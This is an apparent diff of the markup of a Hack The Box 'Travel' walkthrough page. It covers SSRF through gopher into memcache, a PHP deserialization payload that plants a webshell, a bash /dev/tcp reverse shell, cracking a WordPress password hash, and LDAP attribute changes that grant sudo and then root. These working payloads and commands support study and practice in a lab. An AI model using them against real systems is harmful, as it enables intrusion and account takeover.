-<pre tabindex="0" aria-label="Code or terminal block 19"><code>GET / HTTP/1.1
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 19"><span class="article-code-toolbar" data-language="text"></span><code>GET / HTTP/1.1
 Host: 127.0.0.1:11211
 User-Agent: curl/7.68.0
 Accept: */*
@@ -361,16 +365,16 @@ Accept: */*
 <h3 id="4-3-understanding-memcache-key-generation">4.3 Understanding Memcache Key Generation</h3>
 <p>Before we can poison the cache, we need to know <strong>the exact key name</strong>. SimplePie generates it dynamically.</p>
 <p><strong>Step 1: The feed URL is hashed</strong></p>
-<pre tabindex="0" aria-label="php code or terminal block 20"><code class="language-php" data-language="php">$cache_name_function = 'md5';
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 20"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">$cache_name_function = 'md5';
 $filename = md5($url);
 </code></pre>
 <p>For the default feed:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash">echo -n 'http://www.travel.htb/newsfeed/customfeed.xml' | md5sum
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo -n 'http://www.travel.htb/newsfeed/customfeed.xml' | md5sum
 # REDACTED_HASH_OR_FLAG
 </code></pre>
 <p><strong>Step 2: Append the type</strong>
-The cache type for feed data is <code>spc</code>:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">echo -n 'REDACTED_HASH_OR_FLAG:spc' | md5sum
+The cache type for feed data is <code class="article-code-short">spc</code>:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo -n 'REDACTED_HASH_OR_FLAG:spc' | md5sum
 # REDACTED_HASH_OR_FLAG
 </code></pre>
 <p><strong>Step 3: Add the prefix</strong>
@@ -380,7 +384,7 @@ From <code>rss_template.php</code>: <code>prefix=xct_</code></p>
 We could host our own feed and calculate a new key, but using the default key is faster. The only risk is that someone else might overwrite it, but on a private instance, that's not an issue.</p>
 <h3 id="4-4-crafting-the-serialized-payload">4.4 Crafting the Serialized Payload</h3>
 <p>We create a local PHP script to generate the exact serialized string:</p>
-<pre tabindex="0" aria-label="php code or terminal block 23"><code class="language-php" data-language="php">&lt;?php
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 23"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;?php
 class TemplateHelper {
     public $file;
     public $data;
@@ -393,59 +397,59 @@ $obj = new TemplateHelper();
 echo serialize($obj);
 ?&gt;
 </code></pre>
-<p><strong>Why <code>public</code> instead of <code>private</code>?</strong>
-In the original source, <code>$file</code> and <code>$data</code> are <code>private</code>. However, PHP's serialization format for private properties includes null bytes and class names, making manual crafting error-prone. Using <code>public</code> in our payload works because PHP's deserialization engine <strong>matches properties by name</strong>, and the <code>__wakeup()</code> method reinitializes them through <code>init()</code>.</p>
+<p><strong>Why <code class="article-code-short">public</code> instead of <code class="article-code-short">private</code>?</strong>
+In the original source, <code class="article-code-short">$file</code> and <code class="article-code-short">$data</code> are <code class="article-code-short">private</code>. However, PHP's serialization format for private properties includes null bytes and class names, making manual crafting error-prone. Using <code class="article-code-short">public</code> in our payload works because PHP's deserialization engine <strong>matches properties by name</strong>, and the <code>__wakeup()</code> method reinitializes them through <code class="article-code-short">init()</code>.</p>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 24"><code>O:14:"TemplateHelper":2:{s:4:"file";s:9:"shell.php";s:4:"data";s:34:"&lt;?php system($_REQUEST["cmd"]); ?&gt;";}
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 24"><span class="article-code-toolbar" data-language="text"></span><code>O:14:"TemplateHelper":2:{s:4:"file";s:9:"shell.php";s:4:"data";s:34:"&lt;?php system($_REQUEST["cmd"]); ?&gt;";}
 </code></pre>
-<p><strong>Length: 106 bytes.</strong> This is important for the memcache <code>SET</code> command.</p>
+<p><strong>Length: 106 bytes.</strong> This is important for the memcache <code class="article-code-short">SET</code> command.</p>
 <h3 id="4-5-the-memcache-set-command">4.5 The Memcache SET Command</h3>
 <p>Memcache protocol for storing data:</p>
-<pre tabindex="0" aria-label="Code or terminal block 25"><code>set &lt;key&gt; &lt;flags&gt; &lt;exptime&gt; &lt;bytes&gt;\r\n
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 25"><span class="article-code-toolbar" data-language="text"></span><code>set &lt;key&gt; &lt;flags&gt; &lt;exptime&gt; &lt;bytes&gt;\r\n
 &lt;value&gt;\r\n
 </code></pre>
 <p>For our attack:</p>
-<pre tabindex="0" aria-label="Code or terminal block 26"><code>set xct_4e5612ba079c530a6b1f148c0b352241 4 0 106\r\n
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 26"><span class="article-code-toolbar" data-language="text"></span><code>set xct_4e5612ba079c530a6b1f148c0b352241 4 0 106\r\n
 O:14:"TemplateHelper":2:{s:4:"file";s:9:"shell.php";s:4:"data";s:34:"&lt;?php system($_REQUEST["cmd"]); ?&gt;";}\r\n
 </code></pre>
 <ul>
-<li><code>4</code> = flags (arbitrary, mimics what SimplePie uses)</li>
-<li><code>0</code> = expiry (never expire, or 0 = immediate, but memcache still stores it)</li>
-<li><code>106</code> = exact byte length of the payload</li>
+<li><code class="article-code-short">4</code> = flags (arbitrary, mimics what SimplePie uses)</li>
+<li><code class="article-code-short">0</code> = expiry (never expire, or 0 = immediate, but memcache still stores it)</li>
+<li><code class="article-code-short">106</code> = exact byte length of the payload</li>
 </ul>
 <h3 id="4-6-the-gopher-url">4.6 The Gopher URL</h3>
 <p>We URL-encode the memcache command for Gopher:</p>
-<pre tabindex="0" aria-label="Code or terminal block 27"><code>gopher://2130706433:11211/_%0d%0aset%20xct_4e5612ba079c530a6b1f148c0b352241%204%200%20106%0d%0aO:14:%22TemplateHelper%22:2:%7Bs:4:%22file%22%3Bs:9:%22shell.php%22%3Bs:4:%22data%22%3Bs:34:%22%3C%3Fphp%20system%28%24_REQUEST%5B%22cmd%22%5D%29%3B%20%3F%3E%22%3B%7D%0d%0a
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 27"><span class="article-code-toolbar" data-language="text"></span><code>gopher://2130706433:11211/_%0d%0aset%20xct_4e5612ba079c530a6b1f148c0b352241%204%200%20106%0d%0aO:14:%22TemplateHelper%22:2:%7Bs:4:%22file%22%3Bs:9:%22shell.php%22%3Bs:4:%22data%22%3Bs:34:%22%3C%3Fphp%20system%28%24_REQUEST%5B%22cmd%22%5D%29%3B%20%3F%3E%22%3B%7D%0d%0a
 </code></pre>
 <p><strong>Breaking it down:</strong></p>
 <ul>
 <li><code>gopher://</code> = protocol</li>
 <li><code>2130706433</code> = decimal IP for 127.0.0.1 (bypasses safe())</li>
-<li><code>:11211</code> = memcache port</li>
-<li><code>/_</code> = Gopher path separator + payload start</li>
-<li><code>%0d%0a</code> = CRLF (line endings memcache expects)</li>
-<li><code>%20</code> = spaces</li>
-<li><code>%22</code>, <code>%3B</code>, <code>%7B</code>, <code>%7D</code>, <code>%28</code>, <code>%29</code>, <code>%5B</code>, <code>%5D</code> = URL-encoded special characters</li>
+<li><code class="article-code-short">:11211</code> = memcache port</li>
+<li><code class="article-code-short">/_</code> = Gopher path separator + payload start</li>
+<li><code class="article-code-short">%0d%0a</code> = CRLF (line endings memcache expects)</li>
+<li><code class="article-code-short">%20</code> = spaces</li>
+<li><code class="article-code-short">%22</code>, <code class="article-code-short">%3B</code>, <code class="article-code-short">%7B</code>, <code class="article-code-short">%7D</code>, <code class="article-code-short">%28</code>, <code class="article-code-short">%29</code>, <code class="article-code-short">%5B</code>, <code class="article-code-short">%5D</code> = URL-encoded special characters</li>
 </ul>
 <h3 id="4-7-executing-the-attack">4.7 Executing the Attack</h3>
 <p><strong>Step 1: Poison the cache</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 28"><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/?custom_feed_url&amp;url=gopher://2130706433:11211/_%0d%0aset%20xct_4e5612ba079c530a6b1f148c0b352241%204%200%20106%0d%0aO:14:%22TemplateHelper%22:2:%7Bs:4:%22file%22%3Bs:9:%22shell.php%22%3Bs:4:%22data%22%3Bs:34:%22%3C%3Fphp%20system%28%24_REQUEST%5B%22cmd%22%5D%29%3B%20%3F%3E%22%3B%7D%0d%0a"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 28"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/?custom_feed_url&amp;url=gopher://2130706433:11211/_%0d%0aset%20xct_4e5612ba079c530a6b1f148c0b352241%204%200%20106%0d%0aO:14:%22TemplateHelper%22:2:%7Bs:4:%22file%22%3Bs:9:%22shell.php%22%3Bs:4:%22data%22%3Bs:34:%22%3C%3Fphp%20system%28%24_REQUEST%5B%22cmd%22%5D%29%3B%20%3F%3E%22%3B%7D%0d%0a"
 </code></pre>
 <p><strong>Step 2: Verify poisoning</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 29"><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/?debug" | grep TemplateHelper
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 29"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/?debug" | grep TemplateHelper
 </code></pre>
 <p>If you see the serialized object in the debug output, the cache now contains our payload.</p>
 <p><strong>Step 3: Trigger deserialization</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 30"><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/" &gt; /dev/null
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 30"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/awesome-rss/" &gt; /dev/null
 </code></pre>
 <p>When SimplePie initializes, it reads from memcache, calls <code>unserialize()</code> on our payload, which triggers <code>__wakeup()</code>, which writes <code>shell.php</code>.</p>
 <p><strong>Step 4: Confirm RCE</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 31"><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/wp-content/themes/twentytwenty/logs/shell.php?cmd=id"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 31"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://blog.travel.htb/wp-content/themes/twentytwenty/logs/shell.php?cmd=id"
 </code></pre>
 <p><strong>Expected:</strong> <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></p>
 <h3 id="4-8-upgrading-to-a-reverse-shell">4.8 Upgrading to a Reverse Shell</h3>
 <p>A webshell is fine, but an interactive shell is better. We use bash's built-in TCP redirection:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 32"><code class="language-bash" data-language="bash"># On Kali (listener)
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 32"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># On Kali (listener)
 nc -lvnp 4444
 
 # Trigger reverse shell via webshell
@@ -455,7 +459,7 @@ curl -G "http://blog.travel.htb/wp-content/themes/twentytwenty/logs/shell.php" \
 <p><strong>Mechanism:</strong>
 Bash can open TCP connections using <code>/dev/tcp/host/port</code> pseudo-devices. We redirect stdin (0), stdout (1), and stderr (2) to that TCP socket, giving the attacker a fully interactive shell.</p>
 <p><strong>Stabilizing the shell (optional but recommended):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 33"><code class="language-bash" data-language="bash">python3 -c 'import pty; pty.spawn("/bin/bash")'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 33"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -c 'import pty; pty.spawn("/bin/bash")'
 # Press Ctrl+Z to background
 # On Kali:
 stty raw -echo; fg
@@ -465,7 +469,7 @@ export TERM=xterm
 <hr>
 <h2 id="phase-5-post-exploitation-escaping-the-container">Phase 5: Post-Exploitation: Escaping the Container</h2>
 <h3 id="5-1-discovering-we-re-in-a-container">5.1 Discovering We're in a Container</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 34"><code class="language-bash" data-language="bash">www-data@blog:/$ ls -la /.dockerenv
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 34"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">www-data@blog:/$ ls -la /.dockerenv
 -rwxr-xr-x 1 root root 0 Apr 23 18:44 .dockerenv
 www-data@blog:/$ hostname
 blog
@@ -474,7 +478,7 @@ www-data@blog:/$ ip addr
 <p><strong>Indicators of a container:</strong></p>
 <ul>
 <li><code>.dockerenv</code> file exists</li>
-<li>Hostname is <code>blog</code> (not <code>travel</code>)</li>
+<li>Hostname is <code class="article-code-short">blog</code> (not <code class="article-code-short">travel</code>)</li>
 <li>IP is in the Docker range (<code>172.30.0.10/24</code>)</li>
 <li>Limited process list</li>
 </ul>
@@ -486,29 +490,29 @@ Containers are sandboxed, but they often share resources with the host. Look for
 <li>Credential files or backups that were copied into the container</li>
 </ul>
 <h3 id="5-2-finding-the-database-backup">5.2 Finding the Database Backup</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 35"><code class="language-bash" data-language="bash">www-data@blog:/$ ls -la /opt/wordpress/
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 35"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">www-data@blog:/$ ls -la /opt/wordpress/
 backup-13-04-2020.sql
 </code></pre>
 <p><strong>Why is this here?</strong>
 This is a <strong>snapshot of the database from before deployment</strong>. Developers often create backups during migrations or before updates, then forget to remove them. The file is readable by any user.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 36"><code class="language-bash" data-language="bash">cat /opt/wordpress/backup-13-04-2020.sql | tail -n 20
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 36"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /opt/wordpress/backup-13-04-2020.sql | tail -n 20
 </code></pre>
 <p><strong>Discovery:</strong></p>
-<pre tabindex="0" aria-label="sql code or terminal block 37"><code class="language-sql" data-language="sql">INSERT INTO `wp_users` VALUES 
+<pre data-code-bar role="group" tabindex="0" aria-label="sql code, block 37"><span class="article-code-toolbar" data-language="sql"></span><code class="language-sql" data-language="sql">INSERT INTO `wp_users` VALUES 
 (1,'admin','$P$BIRXVj/ZG0YRiBH8gnRy0chBx67WuK/','admin','admin@travel.htb',...),
 (2,'lynik-admin','$P$B/wzJzd3pj/n7oTe2GGpi5HcIl4ppc.','lynik-admin','lynik@travel.htb',...);
 </code></pre>
 <h3 id="5-3-understanding-the-hash-format">5.3 Understanding the Hash Format</h3>
 <p>The hash <code>$P$B/wzJzd3pj/n7oTe2GGpi5HcIl4ppc.</code> is a <strong>WordPress/phppass</strong> hash:</p>
 <ul>
-<li><code>$P$</code> = phpass identifier</li>
-<li><code>B/</code> = iteration count log2 (encoded)</li>
+<li><code class="article-code-short">$P$</code> = phpass identifier</li>
+<li><code class="article-code-short">B/</code> = iteration count log2 (encoded)</li>
 <li>The rest = salt + hash</li>
 </ul>
 <p><strong>Why crack this?</strong>
 <code>lynik-admin</code> sounds like a system user, not just a WordPress user. If we can crack this, we might be able to <strong>reuse the password</strong> for SSH.</p>
 <h3 id="5-4-cracking-the-hash">5.4 Cracking the Hash</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 38"><code class="language-bash" data-language="bash"># On Kali
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 38"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># On Kali
 echo 'lynik-admin:$P$B/wzJzd3pj/n7oTe2GGpi5HcIl4ppc.' &gt; hash.txt
 john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
 </code></pre>
@@ -519,38 +523,38 @@ John (or Hashcat) takes each password from the wordlist, hashes it with the same
 <h2 id="phase-6-moving-to-the-host-via-ssh">Phase 6: Moving to the Host via SSH</h2>
 <h3 id="6-1-why-ssh">6.1 Why SSH?</h3>
 <p>We could try to escape the container via kernel exploits or mounted volumes, but those are unreliable. <strong>Credential reuse</strong> is much faster. If <code>lynik-admin</code> uses the same password for SSH, we can walk right out of the container.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 39"><code class="language-bash" data-language="bash">ssh lynik-admin@10.129.2.151
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 39"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh lynik-admin@10.129.2.151
 # password: REDACTED
 </code></pre>
 <p><strong>Why it works:</strong>
 The SSH server is configured to allow password authentication for <code>lynik-admin</code> (and <code>trvl-admin</code>), while everyone else must use keys. This is visible in <code>/etc/ssh/sshd_config</code>:</p>
-<pre tabindex="0" aria-label="Code or terminal block 40"><code>PasswordAuthentication no
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 40"><span class="article-code-toolbar" data-language="text"></span><code>PasswordAuthentication no
 Match User trvl-admin,lynik-admin
     PasswordAuthentication yes
 </code></pre>
 <h3 id="6-2-grabbing-the-user-flag">6.2 Grabbing the User Flag</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 41"><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat user.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 41"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat user.txt
 9aecc[redacted]fdbffb07
 </code></pre>
 <hr>
 <h2 id="phase-7-privilege-escalation-to-root-via-ldap">Phase 7: Privilege Escalation to Root via LDAP</h2>
 <h3 id="7-1-finding-ldap-credentials">7.1 Finding LDAP Credentials</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 42"><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat ~/.ldaprc
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 42"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat ~/.ldaprc
 HOST ldap.travel.htb
 BASE dc=travel,dc=htb
 BINDDN cn=lynik-admin,dc=travel,dc=htb
 </code></pre>
 <p>This file tells the LDAP client how to connect. But the password is missing.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 43"><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat ~/.viminfo
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 43"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat ~/.viminfo
 </code></pre>
-<p>Inside <code>.viminfo</code>, we find:</p>
-<pre tabindex="0" aria-label="Code or terminal block 44"><code>""1	LINE	0
+<p>Inside <code class="article-code-short">.viminfo</code>, we find:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 44"><span class="article-code-toolbar" data-language="text"></span><code>""1	LINE	0
 	BINDPW Theroadlesstraveled
 </code></pre>
-<p><strong>What is <code>.viminfo</code>?</strong>
-Vim stores history, registers, and deleted text in <code>.viminfo</code>. The developer edited <code>.ldaprc</code>, deleted the <code>BINDPW</code> line, saved the file, but <strong>Vim remembered the deletion</strong>. This is a classic OPSEC failure.</p>
+<p><strong>What is <code class="article-code-short">.viminfo</code>?</strong>
+Vim stores history, registers, and deleted text in <code class="article-code-short">.viminfo</code>. The developer edited <code class="article-code-short">.ldaprc</code>, deleted the <code class="article-code-short">BINDPW</code> line, saved the file, but <strong>Vim remembered the deletion</strong>. This is a classic OPSEC failure.</p>
 <h3 id="7-2-ldap-enumeration">7.2 LDAP Enumeration</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 45"><code class="language-bash" data-language="bash">lynik-admin@travel:~$ ldapsearch -x -w Theroadlesstraveled
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 45"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">lynik-admin@travel:~$ ldapsearch -x -w Theroadlesstraveled
 </code></pre>
 <p><strong>What this shows:</strong></p>
 <ul>
@@ -562,7 +566,7 @@ Vim stores history, registers, and deleted text in <code>.viminfo</code>. The de
 <p>
 As an LDAP admin, we have <strong>write access</strong> to user attributes. In environments where SSH authenticates against LDAP, modifying LDAP is equivalent to modifying <code>/etc/passwd</code> and <code>/etc/shadow</code>.</p>
 <h3 id="7-3-understanding-the-ssh-ldap-integration">7.3 Understanding the SSH/LDAP Integration</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 46"><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat /etc/ssh/sshd_config | grep -v '^#' | grep .
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 46"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">lynik-admin@travel:~$ cat /etc/ssh/sshd_config | grep -v '^#' | grep .
 AuthorizedKeysCommand /usr/bin/sss_ssh_authorizedkeys
 AuthorizedKeysCommandUser nobody
 PasswordAuthentication no
@@ -577,39 +581,39 @@ Match User trvl-admin,lynik-admin
 <li><code>PasswordAuthentication no</code> means most users <strong>must</strong> use keys</li>
 </ul>
 <p><strong>The implication:</strong>
-If we add an <code>sshPublicKey</code> attribute to any LDAP user, we can SSH as them. If we also set their <code>gidNumber</code> to <code>27</code> (the <code>sudo</code> group) and give them a password, we can <code>sudo su -</code> to root.</p>
+If we add an <code>sshPublicKey</code> attribute to any LDAP user, we can SSH as them. If we also set their <code>gidNumber</code> to <code class="article-code-short">27</code> (the <code class="article-code-short">sudo</code> group) and give them a password, we can <code>sudo su -</code> to root.</p>
 <h3 id="7-4-why-we-can-t-just-modify-root">7.4 Why We Can't Just Modify Root</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 47"><code class="language-bash" data-language="bash">cat /etc/sssd/sssd.conf
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 47"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /etc/sssd/sssd.conf
 </code></pre>
-<pre tabindex="0" aria-label="ini code or terminal block 48"><code class="language-ini" data-language="ini">[nss]
+<pre data-code-bar role="group" tabindex="0" aria-label="ini code, block 48"><span class="article-code-toolbar" data-language="ini"></span><code class="language-ini" data-language="ini">[nss]
 filter_users = root
 filter_groups = root
 </code></pre>
 <p>SSSD (System Security Services Daemon) explicitly <strong>filters out root</strong> from LDAP lookups. The system is designed to prevent exactly the attack we're attempting on root. So we pick another user.</p>
 <h3 id="7-5-the-target-johnny">7.5 The Target: Johnny</h3>
-<p>We pick <code>johnny</code> (uid=5004) arbitrarily - any user in the LDAP <code>users</code> OU would work. Our goal is three modifications:</p>
+<p>We pick <code class="article-code-short">johnny</code> (uid=5004) arbitrarily - any user in the LDAP <code class="article-code-short">users</code> OU would work. Our goal is three modifications:</p>
 <ol>
 <li><strong>Add SSH key</strong> so we can log in</li>
-<li><strong>Change <code>gidNumber</code> to 27</strong> so he's in the <code>sudo</code> group</li>
-<li><strong>Set <code>userPassword</code></strong> so we can authenticate with <code>sudo</code></li>
+<li><strong>Change <code>gidNumber</code> to 27</strong> so he's in the <code class="article-code-short">sudo</code> group</li>
+<li><strong>Set <code>userPassword</code></strong> so we can authenticate with <code class="article-code-short">sudo</code></li>
 </ol>
 <h3 id="7-6-understanding-ldif-ldap-data-interchange-format">7.6 Understanding LDIF (LDAP Data Interchange Format)</h3>
 <p>An LDIF file describes changes to LDAP entries. The format is strict:</p>
-<pre tabindex="0" aria-label="ldif code or terminal block 49"><code class="language-ldif" data-language="ldif">dn: &lt;distinguished name&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="ldif code, block 49"><span class="article-code-toolbar" data-language="ldif"></span><code class="language-ldif" data-language="ldif">dn: &lt;distinguished name&gt;
 changeType: modify
 &lt;operation&gt;: &lt;attribute&gt;
 &lt;attribute&gt;: &lt;value&gt;
 -
 </code></pre>
 <ul>
-<li><code>dn</code> = the full path to the object in LDAP</li>
+<li><code class="article-code-short">dn</code> = the full path to the object in LDAP</li>
 <li><code>changeType: modify</code> = we're editing, not creating</li>
-<li><code>replace:</code> = overwrite existing value</li>
-<li><code>add:</code> = add new attribute</li>
-<li><code>-</code> = separator between operations</li>
+<li><code class="article-code-short">replace:</code> = overwrite existing value</li>
+<li><code class="article-code-short">add:</code> = add new attribute</li>
+<li><code class="article-code-short">-</code> = separator between operations</li>
 </ul>
 <h3 id="7-7-creating-the-payload-ldif">7.7 Creating the Payload LDIF</h3>
-<pre tabindex="0" aria-label="ldif code or terminal block 50"><code class="language-ldif" data-language="ldif">dn: uid=johnny,ou=users,ou=linux,ou=servers,dc=travel,dc=htb
+<pre data-code-bar role="group" tabindex="0" aria-label="ldif code, block 50"><span class="article-code-toolbar" data-language="ldif"></span><code class="language-ldif" data-language="ldif">dn: uid=johnny,ou=users,ou=linux,ou=servers,dc=travel,dc=htb
 changeType: modify
 replace: gidNumber
 gidNumber: 27
@@ -626,17 +630,17 @@ sshPublicKey: ssh-rsa REDACTED_ENCODED_LAB_MATERIAL kali@kali
 <p><strong>Why we need <code>ldapPublicKey</code>:</strong>
 The <code>sshPublicKey</code> attribute isn't valid for all object classes. We must first add the <code>ldapPublicKey</code> object class to the user's entry, which then allows the <code>sshPublicKey</code> attribute.</p>
 <h3 id="7-8-applying-the-ldap-changes">7.8 Applying the LDAP Changes</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 51"><code class="language-bash" data-language="bash">ldapadd -D "cn=lynik-admin,dc=travel,dc=htb" -w Theroadlesstraveled -f /dev/shm/johnny.ldif
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 51"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ldapadd -D "cn=lynik-admin,dc=travel,dc=htb" -w Theroadlesstraveled -f /dev/shm/johnny.ldif
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 52"><code>modifying entry "uid=johnny,ou=users,ou=linux,ou=servers,dc=travel,dc=htb"
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 52"><span class="article-code-toolbar" data-language="text"></span><code>modifying entry "uid=johnny,ou=users,ou=linux,ou=servers,dc=travel,dc=htb"
 </code></pre>
 <h3 id="7-9-verifying-the-changes">7.9 Verifying the Changes</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 53"><code class="language-bash" data-language="bash">/usr/bin/sss_ssh_authorizedkeys johnny
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 53"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">/usr/bin/sss_ssh_authorizedkeys johnny
 </code></pre>
 <p>This should print the SSH public key we just added, confirming SSH will accept it.</p>
 <h3 id="7-10-ssh-as-johnny">7.10 SSH as Johnny</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 54"><code class="language-bash" data-language="bash"># On Kali
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 54"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># On Kali
 ssh -i /tmp/travel_key johnny@10.129.2.151
 </code></pre>
 <p><strong>What happens:</strong></p>
@@ -645,47 +649,47 @@ ssh -i /tmp/travel_key johnny@10.129.2.151
 <li>The server runs <code>sss_ssh_authorizedkeys johnny</code></li>
 <li>This queries LDAP, finds our key</li>
 <li>Authentication succeeds</li>
-<li>We log in as <code>johnny</code></li>
+<li>We log in as <code class="article-code-short">johnny</code></li>
 </ul>
-<pre tabindex="0" aria-label="bash code or terminal block 55"><code class="language-bash" data-language="bash">johnny@travel:~$ id
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 55"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">johnny@travel:~$ id
 uid=5004(johnny) gid=27(sudo) groups=27(sudo),5000(domainusers)
 </code></pre>
 <p><strong>The <code>gid=27(sudo)</code> is the key.</strong> Johnny is now a member of the sudo group.</p>
 <h3 id="7-11-becoming-root">7.11 Becoming Root</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 56"><code class="language-bash" data-language="bash">johnny@travel:~$ sudo su -
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 56"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">johnny@travel:~$ sudo su -
 [sudo] password for johnny: hacked123
 root@travel:~#
 </code></pre>
 <p><strong>Why <code>sudo su -</code> works:</strong></p>
 <ul>
-<li>The <code>sudo</code> group is defined in <code>/etc/sudoers</code> as having full sudo access</li>
-<li>Johnny's password is <code>REDACTED</code> (stored in LDAP, synced by SSSD)</li>
-<li><code>su -</code> switches to root and loads root's environment</li>
+<li>The <code class="article-code-short">sudo</code> group is defined in <code>/etc/sudoers</code> as having full sudo access</li>
+<li>Johnny's password is <code class="article-code-short">REDACTED</code> (stored in LDAP, synced by SSSD)</li>
+<li><code class="article-code-short">su -</code> switches to root and loads root's environment</li>
 </ul>
 <h3 id="7-12-the-root-flag">7.12 The Root Flag</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 57"><code class="language-bash" data-language="bash">root@travel:~# cat /root/root.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 57"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">root@travel:~# cat /root/root.txt
 4b10d5[redacted]ff045abc5
 </code></pre>
 <hr>
 <h2 id="phase-8-lessons-learned-and-defense">Phase 8: Lessons Learned &amp; Defense</h2>
